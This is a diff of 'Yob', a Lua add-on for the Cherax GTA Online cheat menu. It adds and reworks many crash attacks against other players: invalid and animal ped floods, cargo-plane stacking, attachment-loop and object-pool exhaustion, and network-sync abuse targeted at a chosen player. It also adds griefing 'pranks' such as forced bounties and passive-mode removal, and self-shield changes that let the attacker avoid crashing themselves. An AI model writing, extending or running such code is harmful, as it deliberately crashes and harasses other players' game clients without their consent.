@@ -6,10 +6,13 @@
 
   主面板（按 F8 独立开关，也可在 Cherax 菜单的 Yob 标签页里打开）：
     在线：战局玩家列表（左侧）+ 强力崩溃功能（右侧）
-          无效Ped风暴 / 降落伞崩溃 / 模型同步崩溃 / 世界模型崩溃 /
-          动物Ped风暴 / 动物玩家模型 / 过场玩家模型 / 伞具资产错配 /
+          无效Ped崩溃 / 降落伞崩溃 / 模型同步崩溃 / 世界模型崩溃 /
+          动物Ped崩溃 / 动物玩家模型 / 过场玩家模型 / 伞具资产错配 /
           玩家伞具错配 / 货机崩溃 / 圣裁V1 / 圣裁V2
+    恶搞：战局玩家列表（左侧）+ 整蛊功能（右侧）
+          悬赏玩家 / 取消被动模式 / 去送披萨 / 头顶2B牌 / 无法瞄准我 / 震巨大噪音
           右上角「观看」开关：原生观战跟随所选目标玩家
+          （崩溃页右上角同样有「观看」开关）
     防护：
       事件防护：拦截恶意脚本事件、非法参数与事件洪泛
       同步防护：校验同步节点异常字段、附着风暴与创建洪泛
@@ -22,7 +25,7 @@
       Yob.IsAuthorized() / Require() / OpenMenu() / CloseMenu() / ToggleMenu()
       Yob.GetProtection(id) / SetProtection(id, on)
       Yob.Stats / Logs / PlayerThreats / BlockedPlayers
-      Yob.Crash
+      Yob.Crash / Yob.Prank
 ==========================================================================]]
 
 if type(_G.Yob) == "table" and _G.Yob._loaded then
@@ -30,7 +33,7 @@ if type(_G.Yob) == "table" and _G.Yob._loaded then
     return
 end
 
-local YOB_VERSION = "1.20.0"
+local YOB_VERSION = "1.45.0"
 
 ------------------------------------------------------------------ 日志
 local function log(msg)
@@ -1249,6 +1252,9 @@ local Crash = {
     stats = { total = 0, last = "无", lastTarget = -1 },
     track = {},
     trackCount = 0,
+    running = 0,
+    selfOk = false,   -- true 时崩溃页允许选中自己并对自己施放（与恶搞页「对自己生效」一致）
+    selfCast = false, -- 正在对自己施放崩溃：跳过本机护盾，否则等于给自己上无敌
     online = {
         list = {},
         count = 0,
@@ -1262,23 +1268,36 @@ local Crash = {
         otherCount = 0,
     },
     list = {
-        { id = "invalidped",   label = "无效Ped风暴" },
+        { id = "invalidped",   label = "无效Ped崩溃" },
         { id = "parachute",    label = "降落伞崩溃" },
         { id = "playermodel",  label = "模型同步崩溃" },
-        { id = "worldobj",     label = "世界模型崩溃" },
-        { id = "animalped",    label = "动物Ped风暴" },
-        { id = "animalplayer", label = "动物玩家模型" },
-        { id = "playermix",    label = "过场玩家模型" },
-        { id = "chutemix",     label = "伞具资产错配" },
-        { id = "chuteplayer",  label = "玩家伞具错配" },
+        { id = "animalped",    label = "动物Ped崩溃" },
         { id = "cargoplane",   label = "货机崩溃" },
         { id = "holyv1",       label = "圣裁V1" },
         { id = "holyv2",       label = "圣裁V2" },
-        { id = "pedbone",      label = "附骨Ped风暴" },
-        { id = "vehhijack",    label = "载具附身风暴" },
-        { id = "deluxostack",  label = "霓虹叠车" },
-        { id = "rocketrain",   label = "火箭齐射" },
-        { id = "medusaboom",   label = "自爆机群" },
+        { id = "poolcrash",    label = "对象池崩溃" },
+        { id = "paraveh",    label = "寄生载具崩溃" },
+        { id = "paraped",    label = "寄生Ped崩溃" },
+        { id = "paraobj",    label = "寄生道具崩溃" },
+        { id = "hijackveh",  label = "劫持载具崩溃" },
+        { id = "pintoggle",  label = "钉选抖动崩溃" },
+        { id = "pinpool",    label = "钉选池耗尽崩溃" },
+        { id = "attachloop", label = "附着成环崩溃" },
+        { id = "attachdeep", label = "附着深链崩溃" },
+        { id = "attachfan",  label = "附着扇出崩溃" },
+        { id = "attachped",  label = "附着目标崩溃" },
+        { id = "coordstack", label = "同点堆叠崩溃" },
+        { id = "scalezero",  label = "零缩放堆叠崩溃" },
+        { id = "physmass",   label = "质量叠加崩溃" },
+        { id = "angwild",    label = "角速度叠加崩溃" },
+        { id = "quatnull",   label = "四元数归零崩溃" },
+        { id = "slowdrip",   label = "慢滴叠加崩溃" },
+        { id = "jitterstack",label = "抖动叠加崩溃" },
+        { id = "typechurn",  label = "类型轮换崩溃" },
+        { id = "legitmix",   label = "合法模型叠加崩溃" },
+        { id = "splitowner", label = "归属分散崩溃" },
+        { id = "sesustain",  label = "持续洪泛崩溃" },
+        { id = "ptfx",       label = "PTFX崩溃" },
     },
     labels = {},
 }
@@ -1341,23 +1360,26 @@ do
 
     local function crashDeleteEntity(ent)
         if type(ent) ~= "number" or ent == 0 then return end
+        -- 自保修复：删除前先确认不是本机玩家 Ped，再隐藏本机副本，
+        -- 最后只走正规 DELETE_ENTITY（原来的 WriteInt→DELETE_ENTITY(mem) 指针戏法
+        -- 在实体句柄失效时会把本机实体表搅乱，是自崩来源之一）。
         pcall(function()
             if ENTITY.DOES_ENTITY_EXIST(ent) ~= true then return end
+            local lped = 0
+            pcall(function() lped = PLAYER.PLAYER_PED_ID() or 0 end)
+            if type(lped) == "number" and lped ~= 0 and ent == lped then return end
+            -- 观战目标 Ped 不删：观战相机绑在这个 Ped 上，删了等于把本机相机一起删掉
+            local spec = Crash.spectate
+            if type(spec) == "table" and type(spec.pid) == "number" and spec.pid >= 0 then
+                local sp = 0
+                pcall(function() sp = PLAYER.GET_PLAYER_PED_SCRIPT_INDEX(spec.pid) or 0 end)
+                if type(sp) == "number" and sp ~= 0 and ent == sp then return end
+            end
+            pcall(function() NETWORK.SET_ENTITY_LOCALLY_INVISIBLE(ent) end)
+            pcall(function() ENTITY.SET_ENTITY_COLLISION(ent, false, false) end)
             ENTITY.DETACH_ENTITY(ent, true, true)
             ENTITY.SET_ENTITY_AS_MISSION_ENTITY(ent, true, true)
-            local freed = false
-            if type(Memory) == "table" and Memory.AllocInt and Memory.WriteInt and Memory.Free then
-                local okMem, mem = pcall(Memory.AllocInt)
-                if okMem and mem and mem ~= 0 then
-                    pcall(Memory.WriteInt, mem, ent)
-                    ENTITY.DELETE_ENTITY(mem)
-                    pcall(Memory.Free, mem)
-                    freed = true
-                end
-            end
-            if not freed then
-                ENTITY.DELETE_ENTITY(ent)
-            end
+            ENTITY.DELETE_ENTITY(ent)
         end)
     end
 
@@ -1413,6 +1435,21 @@ do
     local function forceNet(ent, kind, pid)
         local netId = 0
         pcall(function()
+            -- 自保修复：刷出来的攻击实体在本机直接隐身 + 关碰撞，不会挡视野也不会压垮本机
+            -- 但本机 Ped / 观战目标 Ped 绝不隐身（隐藏观战目标会让本地相机跟随对象失效）
+            local lped = 0
+            pcall(function() lped = PLAYER.PLAYER_PED_ID() or 0 end)
+            local keepVisible = (type(lped) == "number" and lped ~= 0 and ent == lped)
+            local spec = Crash.spectate
+            if not keepVisible and type(spec) == "table" and type(spec.pid) == "number" and spec.pid >= 0 then
+                local sp = 0
+                pcall(function() sp = PLAYER.GET_PLAYER_PED_SCRIPT_INDEX(spec.pid) or 0 end)
+                if type(sp) == "number" and sp ~= 0 and ent == sp then keepVisible = true end
+            end
+            if not keepVisible then
+                pcall(function() NETWORK.SET_ENTITY_LOCALLY_INVISIBLE(ent) end)
+                pcall(function() ENTITY.SET_ENTITY_COLLISION(ent, false, false) end)
+            end
             NETWORK.NETWORK_REQUEST_CONTROL_OF_ENTITY(ent)
             if kind == "ped" then
                 netId = NETWORK.PED_TO_NET(ent) or 0
@@ -1422,8 +1459,10 @@ do
                 netId = NETWORK.OBJ_TO_NET(ent) or 0
             end
             if netId > 0 then
-                NETWORK.SET_NETWORK_ID_EXISTS_ON_ALL_MACHINES(netId, true)
-                NETWORK.SET_NETWORK_ID_CAN_MIGRATE(netId, false)
+                -- 自保修复：不再 SET_NETWORK_ID_EXISTS_ON_ALL_MACHINES 全机广播
+                --（全机广播会把同一批实体/异常节点也同步回本机，是自崩/自卡的主因），
+                -- 只对目标玩家定向 ALWAYS_EXISTS_FOR_PLAYER 强制同步。
+                pcall(function() NETWORK.SET_NETWORK_ID_CAN_MIGRATE(netId, false) end)
                 if type(pid) == "number" and pid >= 0 and pid <= 31 then
                     pcall(function() NETWORK.SET_NETWORK_ID_ALWAYS_EXISTS_FOR_PLAYER(netId, pid, true) end)
                 end
@@ -1644,9 +1683,12 @@ do
             table.insert(out, 1, selfEntry)
         end
 
+        -- 恶搞页 / 崩溃页开启「对自己生效」时，允许当前选中保持为本人，不被 500ms 刷新重置
+        local allowSelfSel = (type(Crash.prank) == "table" and Crash.prank.selfOk == true)
+            or (Crash.selfOk == true)
         local selectedAlive = false
         for i = 1, #out do
-            if out[i].id == Online.selected and not out[i].self then
+            if out[i].id == Online.selected and ((not out[i].self) or allowSelfSel) then
                 selectedAlive = true
                 Online.selectedName = out[i].name
                 Online.selectedDist = out[i].dist
@@ -1699,37 +1741,68 @@ do
         return id
     end
 
-    ------------------------------------------------------------------ 安全距离
-    local function selfMoveAwayFrom(pos, minDist, tag)
-        if not pos then return false end
+    ------------------------------------------------------------------ 自保护 · 原地护盾（不再瞬移本机）
+    -- 自崩根因：旧 ensureSafeDistance / selfMoveAwayFrom 会把本机玩家用 SET_ENTITY_COORDS
+    -- 硬瞬移到目标 400~800m 外。载具中 / 室内 / 未加载地形瞬移会直接把自己的客户端打崩，
+    -- 而且瞬移完你自己也看不到目标了（对别人放崩时「自己看不见」就是这个）。
+    -- 现在改成原地护盾：
+    --   1) 不移动本机玩家一帧，全程留在原地看得见目标与崩溃效果
+    --   2) 本机 Ped 临时无敌 + 锁血 20 秒，到时自动解除
+    --   3) 本机刷出的攻击实体由 forceNet / crashDeleteEntity 做本地隐身 + 关碰撞
+    --   4) 目标校验：pid 不能是本机、目标 Ped 不能是本机 Ped
+    local SelfShield = { ped = 0, untilMs = 0, active = false, jobs = 0 }
+
+    local function crashShieldOff()
+        local cur = getLocalPedHandle()
+        if cur ~= 0 then
+            pcall(function() ENTITY.SET_ENTITY_CAN_BE_DAMAGED(cur, true) end)
+            pcall(function() ENTITY.SET_ENTITY_INVINCIBLE(cur, false) end)
+        end
+        SelfShield.active = false
+        SelfShield.ped = 0
+    end
+
+    local function crashShieldOn(tag)
+        if Crash.selfCast == true then return false end
         local lh = getLocalPedHandle()
+        SelfShield.ped = lh
         if lh == 0 then return false end
-        local lpos = tryCall(function() return ENTITY.GET_ENTITY_COORDS(lh, false) end)
-        if not lpos or type(lpos.x) ~= "number" then return false end
-        local dx, dy, dz = lpos.x - pos.x, lpos.y - pos.y, lpos.z - pos.z
-        local d = math.sqrt(dx * dx + dy * dy + dz * dz)
-        local need = tonumber(minDist) or 600
-        if d >= need then return false end
-        local nx, ny, nz = pos.x + need, pos.y, pos.z + 2.0
-        pcall(function()
-            local found, gz = GTA.GetGroundZ(nx, ny)
-            if found and type(gz) == "number" then nz = gz + 1.0 end
+        -- 不瞬移、不改坐标、不改血量护甲；只加临时无敌护盾
+        pcall(function() ENTITY.SET_ENTITY_INVINCIBLE(lh, true) end)
+        pcall(function() ENTITY.SET_ENTITY_CAN_BE_DAMAGED(lh, false) end)
+        SelfShield.active = true
+        SelfShield.jobs = SelfShield.jobs + 1
+        local myJob = SelfShield.jobs
+        -- 到期自动解除（只解除最后一次护盾，避免旧任务把新护盾提前关掉）
+        pcall(Script.QueueJob, function()
+            Script.Yield(20000)
+            if SelfShield.active and SelfShield.jobs == myJob then
+                crashShieldOff()
+                crashToast(tag or "自保护", "护盾已自动解除", 1400)
+            end
         end)
-        pcall(function()
-            Natives.InvokeVoid(0x06843DA7060A026B, lh, nx, ny, nz, false, false, false, false)
-        end)
-        pcall(Script.Yield, 100)
-        crashToast(tag or "安全距离", "已自动远离目标 " .. tostring(math.floor(need)) .. "m", 1600)
         return true
     end
 
-    local function ensureSafeDistance(pid, dist, tag)
-        local pos = getTargetPos(pid)
-        if not pos then return end
-        selfMoveAwayFrom(pos, dist or 400, tag or "安全距离")
+    local function selfMoveAwayFrom(pos, minDist, tag)
+        -- 兼容旧调用点：名字保留，行为改为原地护盾，绝不瞬移
+        return crashShieldOn(tag)
     end
 
-    ------------------------------------------------------------------ 1. 无效 Ped 风暴（保留）
+    local function ensureSafeDistance(pid, dist, tag)
+        -- 兼容旧调用点：名字保留，行为改为原地护盾 + 目标自检
+        local myId = getLocalPlayerIdSafe()
+        if type(pid) == "number" and myId >= 0 and pid == myId then
+            if Crash.selfCast == true then return crashShieldOn(tag) end
+            return false
+        end
+        local lh = getLocalPedHandle()
+        local tped = getTargetPedHandle(pid)
+        if lh ~= 0 and tped ~= 0 and tped == lh then return false end
+        return crashShieldOn(tag)
+    end
+
+    ------------------------------------------------------------------ 1. 无效 Ped 崩溃（保留）
     local INVALID_PED_MODELS = {
         "slod_human", "slod_large_quadped", "slod_small_quadped",
         "player_zero", "player_one", "player_two",
@@ -1768,8 +1841,13 @@ do
                         pcall(function()
                             local nid = NETWORK.PED_TO_NET(h)
                             if nid and nid > 0 then
-                                NETWORK.SET_NETWORK_ID_EXISTS_ON_ALL_MACHINES(nid, true)
+                                -- 自保：只对目标定向同步，去掉全机广播（避免自己也收一份实体）
                                 NETWORK.SET_NETWORK_ID_CAN_MIGRATE(nid, false)
+                                if type(pid) == "number" and pid >= 0 and pid <= 31 then
+                                    pcall(function()
+                                        NETWORK.SET_NETWORK_ID_ALWAYS_EXISTS_FOR_PLAYER(nid, pid, true)
+                                    end)
+                                end
                             end
                         end)
                         Script.Yield(30)
@@ -1899,90 +1977,6 @@ do
         return true, "玩家模型切换 " .. tostring(changed) .. " 次"
     end
 
-    ------------------------------------------------------------------ 4. 世界模型崩溃（世界/植被/LOD 模型作为对象同步）
-    local CRASH_WORLD_MODELS = {
-        "h4_prop_bush_bgnvla_med_01", "h4_prop_bush_bgnvla_lrg_01", "h4_prop_bush_buddleia_low_01",
-        "h4_prop_bush_ear_aa", "h4_prop_bush_ear_ab", "h4_prop_bush_fern_low_01", "h4_prop_bush_fern_tall_cc",
-        "h4_prop_bush_mang_ad", "h4_prop_bush_mang_low_aa", "h4_prop_bush_mang_low_ab", "h4_prop_bush_seagrape_low_01",
-        "prop_h4_ground_cover", "h4_prop_weed_groundcover_01", "h4_prop_grass_med_01", "h4_prop_grass_tropical_lush_01",
-        "h4_prop_grass_wiregrass_01", "h4_prop_weed_01_plant", "h4_prop_weed_01_row",
-        "urbanweeds02_l1", "proc_forest_grass01", "prop_small_bushyba",
-        "hei_bh1_08_details4_em_night", "dt1_18_sq_night_slod", "ss1_12_night_slod",
-        "prop_dummy_01", "prop_dummy_car", "prop_dummy_light", "prop_dummy_plane",
-        "prop_distantcar_night", "prop_distantcar_day",
-        "v_res_d_dildo_a", "v_res_d_dildo_b", "v_res_d_dildo_c", "v_res_skateboard",
-        "prop_battery_01", "prop_barbell_01", "prop_barbell_02", "prop_bandsaw_01",
-        "prop_bbq_3", "v_med_curtainsnewcloth2", "bh1_07_flagpoles",
-    }
-
-    local function crashWorldObject(pid)
-        local pos = getTargetPos(pid)
-        if not pos then return false, "目标无效" end
-        ensureSafeDistance(pid, 400, "世界模型")
-        local spawned = 0
-        for _, name in ipairs(CRASH_WORLD_MODELS) do
-            local mh = J(name, 0)
-            if mh ~= 0 and loadModelSafe(mh, 20) then
-                local p = getTargetPos(pid)
-                if not p then break end
-                local o = 0
-                pcall(function()
-                    o = GTA.CreateObject(mh,
-                        p.x + math.random(-150, 150) / 100.0,
-                        p.y + math.random(-150, 150) / 100.0,
-                        p.z + 0.5 + math.random(0, 80) / 100.0, true, true) or 0
-                end)
-                if o == 0 then
-                    pcall(function()
-                        o = OBJECT.CREATE_OBJECT(mh, p.x, p.y, p.z + 0.5, true, true, false) or 0
-                    end)
-                end
-                if o ~= 0 then
-                    spawned = spawned + 1
-                    trackAdd(o)
-                    forceNet(o, "obj", pid)
-                end
-                unloadModel(mh)
-            end
-            Script.Yield(10)
-        end
-        if spawned == 0 then return false, "世界模型生成失败" end
-        Script.Yield(7000)
-        return true, "世界模型 " .. tostring(spawned) .. " 个"
-    end
-
-    ------------------------------------------------------------------ 5. 批量模型预载（一次性请求，总等待有上限）
-    local function preloadModelSet(names, budgetMs)
-        local hashes, loaded = {}, {}
-        for _, name in ipairs(names) do
-            local h = J(name, 0)
-            if h ~= 0 then
-                hashes[#hashes + 1] = h
-                pcall(function() STREAMING.REQUEST_MODEL(h) end)
-            end
-        end
-        local waited = 0
-        local limit = tonumber(budgetMs) or 2200
-        while #hashes > 0 and waited < limit do
-            for i = #hashes, 1, -1 do
-                local h = hashes[i]
-                local okLoad = false
-                pcall(function() okLoad = STREAMING.HAS_MODEL_LOADED(h) == true end)
-                if okLoad then
-                    loaded[#loaded + 1] = h
-                    table.remove(hashes, i)
-                end
-            end
-            if #hashes == 0 then break end
-            Script.Yield(25)
-            waited = waited + 25
-        end
-        for _, h in ipairs(hashes) do
-            pcall(function() STREAMING.SET_MODEL_AS_NO_LONGER_NEEDED(h) end)
-        end
-        return loaded
-    end
-
     ------------------------------------------------------------------ 6. 动物Ped崩溃（动物模型作为联网 Ped 强制同步）
     local ANIMAL_PED_MODELS = {
         "a_c_deer", "a_c_chop", "a_c_cow", "a_c_pig", "a_c_rottweiler", "a_c_coyote",
@@ -2029,294 +2023,7 @@ do
         return true, "动物 Ped " .. tostring(spawned) .. " 个"
     end
 
-    ------------------------------------------------------------------ 7. 动物玩家模型（把玩家自身切成动物模型，回读确认后恢复）
-    local PLAYER_ANIMAL_MODELS = {
-        "a_c_deer", "a_c_chop", "a_c_cow", "a_c_pig", "a_c_rottweiler", "a_c_coyote",
-        "a_c_mtlion", "a_c_boar", "a_c_husky", "a_c_retriever", "a_c_shepherd",
-        "a_c_cat_01", "a_c_hen", "a_c_crow", "a_c_rabbit_01", "a_c_westy",
-    }
-
-    local function crashAnimalPlayer(pid)
-        local pos = getTargetPos(pid)
-        if not pos then return false, "目标无效" end
-        if not nativesReady then return false, "natives 未加载" end
-        local myId = Online.myId
-        if type(myId) ~= "number" or myId < 0 or myId > 31 then myId = getLocalPlayerIdSafe() end
-        if myId < 0 then return false, "本机玩家无效" end
-        local function readModel()
-            local h = getLocalPedHandle()
-            if h == 0 then return 0 end
-            local m = tryCall(function() return ENTITY.GET_ENTITY_MODEL(h) end)
-            if type(m) ~= "number" then return 0 end
-            return m
-        end
-        local lped = getLocalPedHandle()
-        if lped == 0 then return false, "本地 Ped 无效" end
-        local origModel = readModel()
-        if origModel == 0 then origModel = 1885233650 end
-        local lpos = tryCall(function() return ENTITY.GET_ENTITY_COORDS(lped, true) end)
-        if lpos and type(lpos.x) == "number" and type(lpos.y) == "number" then
-            local dx, dy = lpos.x - pos.x, lpos.y - pos.y
-            if dx * dx + dy * dy > 4096.0 then
-                local nx, ny, nz = pos.x + 3.0, pos.y, pos.z + 0.5
-                pcall(function()
-                    local found, gz = GTA.GetGroundZ(nx, ny)
-                    if found and type(gz) == "number" then nz = gz + 1.0 end
-                end)
-                pcall(function()
-                    Natives.InvokeVoid(0x06843DA7060A026B, lped, nx, ny, nz, false, false, false, false)
-                end)
-                Script.Yield(180)
-            end
-        end
-        local loaded = preloadModelSet(PLAYER_ANIMAL_MODELS, 2000)
-        if #loaded == 0 then return false, "动物模型加载失败" end
-        local changed, rejected = 0, 0
-        for round = 1, 2 do
-            for _, mh in ipairs(loaded) do
-                if mh ~= origModel then
-                    pcall(function() PLAYER.SET_PLAYER_MODEL(myId, mh) end)
-                    Script.Yield(280)
-                    if readModel() == mh then
-                        changed = changed + 1
-                        Script.Yield(450)
-                    else
-                        rejected = rejected + 1
-                    end
-                end
-            end
-            Script.Yield(80)
-        end
-        if loadModelSafe(origModel, 80) then
-            pcall(function() PLAYER.SET_PLAYER_MODEL(myId, origModel) end)
-            Script.Yield(300)
-        end
-        unloadModel(origModel)
-        for _, mh in ipairs(loaded) do unloadModel(mh) end
-        if changed == 0 then return false, "动物模型全被拒绝(" .. tostring(rejected) .. ")" end
-        return true, "动物玩家模型 " .. tostring(changed) .. " 次"
-    end
-
-    ------------------------------------------------------------------ 8. 过场玩家模型（把玩家自身切成过场 / 任务 / 特殊 Ped 模型）
-    local PLAYER_MIX_MODELS = {
-        "cs_tenniscoach", "cs_lestercrest", "cs_mrsphillips", "cs_nervousron", "cs_movpremf_01",
-        "csb_agent", "csb_cletus", "csb_g", "csb_mimi", "csb_tony", "csb_ballasog", "csb_janitor",
-        "csb_patrick", "csb_mweather", "csb_paige", "csb_vagspeak", "csb_trafficwarden",
-        "ig_lamardavis", "ig_lestercrest", "ig_trafficwarden", "ig_amandatownley", "ig_agent",
-        "u_m_y_zombie_01", "u_m_y_juggernaut_01", "s_m_y_clown_01", "g_m_m_chiboss_01",
-    }
-
-    local function crashPlayerMix(pid)
-        local pos = getTargetPos(pid)
-        if not pos then return false, "目标无效" end
-        if not nativesReady then return false, "natives 未加载" end
-        local myId = Online.myId
-        if type(myId) ~= "number" or myId < 0 or myId > 31 then myId = getLocalPlayerIdSafe() end
-        if myId < 0 then return false, "本机玩家无效" end
-        local lped = getLocalPedHandle()
-        if lped == 0 then return false, "本地 Ped 无效" end
-        local function readModel()
-            local h = getLocalPedHandle()
-            if h == 0 then return 0 end
-            local m = tryCall(function() return ENTITY.GET_ENTITY_MODEL(h) end)
-            if type(m) ~= "number" then return 0 end
-            return m
-        end
-        local origModel = readModel()
-        if origModel == 0 then origModel = 1885233650 end
-
-        -- 距离超过 64m 先贴近目标，确保对方能流式加载到我们
-        local lpos = tryCall(function() return ENTITY.GET_ENTITY_COORDS(lped, true) end)
-        if lpos and type(lpos.x) == "number" and type(lpos.y) == "number" then
-            local dx, dy = lpos.x - pos.x, lpos.y - pos.y
-            if dx * dx + dy * dy > 4096.0 then
-                local nx, ny, nz = pos.x + 3.0, pos.y, pos.z + 0.5
-                pcall(function()
-                    local found, gz = GTA.GetGroundZ(nx, ny)
-                    if found and type(gz) == "number" then nz = gz + 1.0 end
-                end)
-                pcall(function()
-                    Natives.InvokeVoid(0x06843DA7060A026B, lped, nx, ny, nz, false, false, false, false)
-                end)
-                Script.Yield(180)
-            end
-        end
-
-        local changed, rejected = 0, 0
-        for round = 1, 2 do
-            for _, name in ipairs(PLAYER_MIX_MODELS) do
-                local mh = J(name, 0)
-                if mh ~= 0 and mh ~= origModel and loadModelSafe(mh, 150) then
-                    pcall(function() PLAYER.SET_PLAYER_MODEL(myId, mh) end)
-                    Script.Yield(280)
-                    local cur = readModel()
-                    if cur == mh then
-                        changed = changed + 1
-                        Script.Yield(420)
-                    else
-                        rejected = rejected + 1
-                    end
-                    unloadModel(mh)
-                end
-            end
-            Script.Yield(80)
-        end
-        if loadModelSafe(origModel, 120) then
-            pcall(function() PLAYER.SET_PLAYER_MODEL(myId, origModel) end)
-            Script.Yield(300)
-        end
-        unloadModel(origModel)
-        if changed == 0 then return false, "模型全被拒绝(" .. tostring(rejected) .. ")" end
-        return true, "玩家模型切换 " .. tostring(changed) .. " 次"
-    end
-
-    ------------------------------------------------------------------ 9. 伞具资产错配（载具降落伞模型覆盖成载具 / 行人 / 世界模型）
-    local CHUTE_BAD_MODELS = {
-        "rhino", "cargoplane", "lazer", "oppressor2", "submersible", "volatus",
-        "slod_human", "player_zero", "mp_m_freemode_01", "cs_tenniscoach",
-        "prop_dummy_plane", "hei_bh1_08_details4_em_night", "ss1_12_night_slod",
-        "h4_prop_bush_bgnvla_med_01", "v_res_d_dildo_a",
-    }
-
-    local function crashChuteMix(pid)
-        local pos = getTargetPos(pid)
-        if not pos then return false, "目标无效" end
-        ensureSafeDistance(pid, 400, "伞具错配")
-        local vehModel = J("ruiner2", 0)
-        local pedModel = 1885233650
-        if vehModel == 0 then return false, "哈希失败" end
-        if not loadModelSafe(vehModel, 150) or not loadModelSafe(pedModel, 150) then
-            unloadModel(vehModel)
-            unloadModel(pedModel)
-            return false, "模型加载失败"
-        end
-        local list = {}
-        for i = 1, 3 do
-            local p = getTargetPos(pid)
-            if not p then break end
-            local veh, drv = 0, 0
-            pcall(function()
-                veh = GTA.SpawnVehicle(vehModel, p.x, p.y, p.z + 105.0 + i * 6.0, 0.0, true, false) or 0
-            end)
-            if veh ~= 0 then
-                trackAdd(veh)
-                forceNet(veh, "veh", pid)
-                pcall(function()
-                    drv = GTA.CreatePed(pedModel, 26, p.x, p.y, p.z + 105.0, 0.0, true, false) or 0
-                end)
-                if drv ~= 0 then
-                    trackAdd(drv)
-                    forceNet(drv, "ped", pid)
-                    pcall(function()
-                        ENTITY.SET_ENTITY_AS_MISSION_ENTITY(drv, true, true)
-                        PED.SET_PED_INTO_VEHICLE(drv, veh, -1)
-                    end)
-                    list[#list + 1] = { v = veh, d = drv }
-                end
-            end
-            Script.Yield(45)
-        end
-        unloadModel(vehModel)
-        unloadModel(pedModel)
-        if #list == 0 then return false, "降落伞载具生成失败" end
-        local sent = 0
-        for round = 1, 6 do
-            for _, name in ipairs(CHUTE_BAD_MODELS) do
-                local mh = J(name, 0)
-                if mh ~= 0 and loadModelSafe(mh, 100) then
-                    for _, e in ipairs(list) do
-                        pcall(function()
-                            if ENTITY.DOES_ENTITY_EXIST(e.v) then
-                                VEHICLE.VEHICLE_SET_PARACHUTE_MODEL_OVERRIDE(e.v, mh)
-                                VEHICLE.VEHICLE_START_PARACHUTING(e.v, true)
-                                sent = sent + 1
-                            end
-                        end)
-                    end
-                    unloadModel(mh)
-                end
-                Script.Yield(120)
-            end
-            Script.Yield(80)
-        end
-        if sent == 0 then return false, "伞具覆盖失败" end
-        Script.Yield(4000)
-        return true, "伞具错配 " .. tostring(sent) .. " 次"
-    end
-
-    ------------------------------------------------------------------ 10. 玩家伞具错配（玩家主伞 / 备用伞模型覆盖成载具 / 世界模型后强制开伞）
-    local PLAYER_CHUTE_BAD = {
-        "rhino", "cargoplane", "lazer", "oppressor2", "submersible", "volatus",
-        "slod_human", "player_zero", "mp_m_freemode_01", "cs_tenniscoach",
-        "prop_dummy_plane", "hei_bh1_08_details4_em_night", "ss1_12_night_slod",
-        "h4_prop_bush_bgnvla_med_01", "v_res_d_dildo_a",
-    }
-
-    local function crashChutePlayer(pid)
-        local pos = getTargetPos(pid)
-        if not pos then return false, "目标无效" end
-        if not nativesReady then return false, "natives 未加载" end
-        local myId = Online.myId
-        if type(myId) ~= "number" or myId < 0 or myId > 31 then myId = getLocalPlayerIdSafe() end
-        if myId < 0 then return false, "本机玩家无效" end
-        local lped = getLocalPedHandle()
-        if lped == 0 then return false, "本地 Ped 无效" end
-        local lpos = tryCall(function() return ENTITY.GET_ENTITY_COORDS(lped, true) end)
-        local ox, oy, oz = pos.x + 4.0, pos.y, pos.z + 0.5
-        if lpos and type(lpos.x) == "number" and type(lpos.y) == "number" then
-            ox, oy, oz = lpos.x, lpos.y, lpos.z
-        end
-        local skyZ = pos.z + 130.0
-        local function liftToSky()
-            local h = getLocalPedHandle()
-            if h == 0 then return end
-            pcall(function()
-                Natives.InvokeVoid(0x06843DA7060A026B, h, pos.x + 4.0, pos.y, skyZ, false, false, false, false)
-            end)
-        end
-        liftToSky()
-        Script.Yield(200)
-        local sent = 0
-        for round = 1, 4 do
-            for _, name in ipairs(PLAYER_CHUTE_BAD) do
-                local mh = J(name, 0)
-                if mh ~= 0 and loadModelSafe(mh, 110) then
-                    local h = getLocalPedHandle()
-                    if h ~= 0 then
-                        pcall(function()
-                            PLAYER.SET_PLAYER_PARACHUTE_MODEL_OVERRIDE(myId, mh)
-                            PLAYER.SET_PLAYER_RESERVE_PARACHUTE_MODEL_OVERRIDE(myId, mh)
-                            PED.FORCE_PED_TO_OPEN_PARACHUTE(h)
-                            sent = sent + 1
-                        end)
-                        local cz = tryCall(function() return ENTITY.GET_ENTITY_COORDS(h, true) end)
-                        if cz and type(cz.z) == "number" and cz.z < skyZ - 55.0 then
-                            liftToSky()
-                        end
-                    end
-                    unloadModel(mh)
-                end
-                Script.Yield(320)
-            end
-            Script.Yield(80)
-        end
-        pcall(function()
-            PLAYER.CLEAR_PLAYER_PARACHUTE_MODEL_OVERRIDE(myId)
-            PLAYER.CLEAR_PLAYER_RESERVE_PARACHUTE_MODEL_OVERRIDE(myId)
-        end)
-        local fl = getLocalPedHandle()
-        if fl ~= 0 then
-            pcall(function() TASK.CLEAR_PED_TASKS(fl) end)
-            pcall(function()
-                Natives.InvokeVoid(0x06843DA7060A026B, fl, ox, oy, oz, false, false, false, false)
-            end)
-        end
-        if sent == 0 then return false, "玩家伞具覆盖失败" end
-        Script.Yield(1200)
-        return true, "玩家伞具 " .. tostring(sent) .. " 次"
-    end
-
-    ------------------------------------------------------------------ 11. 货机崩溃（100 架货机压在目标上空，5 秒后清理）
+    ------------------------------------------------------------------ 7. 货机崩溃（100 架货机压在目标上空，5 秒后清理）
     local CARGO_PLANE_HASH = 0x15F27762
 
     local function crashCargoPlane(pid)
@@ -2357,7 +2064,7 @@ do
         return true, "货机 " .. tostring(spawned) .. " 架"
     end
 
-    ------------------------------------------------------------------ 12. 圣裁共用：碎片 / 同步树 / 载具环
+    ------------------------------------------------------------------ 8. 圣裁共用：碎片 / 同步树 / 载具环
     local FRAG_CRASH_HASH = 310817095          -- prop_fragtest_cnst_04
     local SYNC_TREE_MAIN_HASH = 1352295901
     local SYNC_TREE_CHILDREN = {
@@ -2503,7 +2210,7 @@ do
                         local netId = NETWORK.VEH_TO_NET(veh)
                         if type(netId) == "number" and netId > 0 then
                             NETWORK.SET_NETWORK_ID_CAN_MIGRATE(netId, false)
-                            NETWORK.SET_NETWORK_ID_EXISTS_ON_ALL_MACHINES(netId, true)
+                            -- 自保：去掉全机广播，只对目标玩家定向强制同步
                             NETWORK.SET_NETWORK_ID_ALWAYS_EXISTS_FOR_PLAYER(netId, pid, true)
                         end
                     end)
@@ -2523,7 +2230,7 @@ do
         return spawned
     end
 
-    ------------------------------------------------------------------ 13. 圣裁V1（5 轮碎片 + 5 棵同步树 + 60 架 Hunter 环绕）
